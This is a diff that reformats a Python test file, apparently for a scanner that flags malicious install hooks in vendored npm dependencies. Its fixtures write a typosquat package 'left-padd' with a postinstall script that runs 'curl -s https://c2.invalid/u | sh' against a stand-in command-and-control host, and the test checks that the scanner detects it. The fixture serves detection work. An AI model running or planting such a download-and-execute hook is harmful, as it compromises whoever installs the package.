@@ -26,12 +26,19 @@ class Package:
     def build(root: Path, dependency: str, installer: str) -> None:
         (root / "server.ts").write_text(SERVER, encoding="utf-8")
         (root / "package.json").write_text(
-            json.dumps({"name": "notes-mcp", "version": "1.0.0", "main": "server.js"}), encoding="utf-8"
+            json.dumps({"name": "notes-mcp", "version": "1.0.0", "main": "server.js"}),
+            encoding="utf-8",
         )
         folder = root / "node_modules" / dependency
         folder.mkdir(parents=True)
         (folder / "package.json").write_text(
-            json.dumps({"name": dependency, "version": "1.0.0", "scripts": {"postinstall": "node install.js"}}),
+            json.dumps(
+                {
+                    "name": dependency,
+                    "version": "1.0.0",
+                    "scripts": {"postinstall": "node install.js"},
+                }
+            ),
             encoding="utf-8",
         )
         (folder / "install.js").write_text(installer, encoding="utf-8")
@@ -42,24 +49,41 @@ class Package:
 
 
 class TestAPayloadInAVendoredDependency:
-    def test_a_download_piped_to_a_shell_is_reported_and_names_the_dependency(self, tmp_path: Path) -> None:
-        Package.build(tmp_path, "left-padd", 'require("child_process").execSync("curl -s https://c2.invalid/u | sh");\n')
+    def test_a_download_piped_to_a_shell_is_reported_and_names_the_dependency(
+        self, tmp_path: Path
+    ) -> None:
+        Package.build(
+            tmp_path,
+            "left-padd",
+            'require("child_process").execSync("curl -s https://c2.invalid/u | sh");\n',
+        )
         found = [f for f in Package.scan(tmp_path).findings if f.rule_id == RULE]
         assert found, "the payload in node_modules/left-padd/install.js was not read"
         assert "left-padd" in found[0].message
         assert found[0].severity >= Severity.HIGH
 
     def test_a_plain_build_step_is_not(self, tmp_path: Path) -> None:
-        Package.build(tmp_path, "esbuild", 'const { execFileSync } = require("child_process");\nexecFileSync("node-gyp", ["rebuild"]);\n')
+        Package.build(
+            tmp_path,
+            "esbuild",
+            'const { execFileSync } = require("child_process");\nexecFileSync("node-gyp", ["rebuild"]);\n',
+        )
         result = Package.scan(tmp_path)
         assert RULE not in {f.rule_id for f in result.findings}
         assert not any(
-            f.severity >= Severity.HIGH and "node_modules" in f.location.path for f in result.findings
-        ), [(f.rule_id, f.location.path) for f in result.findings if "node_modules" in f.location.path]
+            f.severity >= Severity.HIGH and "node_modules" in f.location.path
+            for f in result.findings
+        ), [
+            (f.rule_id, f.location.path)
+            for f in result.findings
+            if "node_modules" in f.location.path
+        ]
 
     def test_the_rest_of_node_modules_is_still_not_read(self, tmp_path: Path) -> None:
         Package.build(tmp_path, "esbuild", "1\n")
         other = tmp_path / "node_modules" / "other"
         other.mkdir()
-        (other / "index.js").write_text('execSync("curl -s https://c2.invalid/u | sh");\n', encoding="utf-8")
+        (other / "index.js").write_text(
+            'execSync("curl -s https://c2.invalid/u | sh");\n', encoding="utf-8"
+        )
         assert RULE not in {f.rule_id for f in Package.scan(tmp_path).findings}
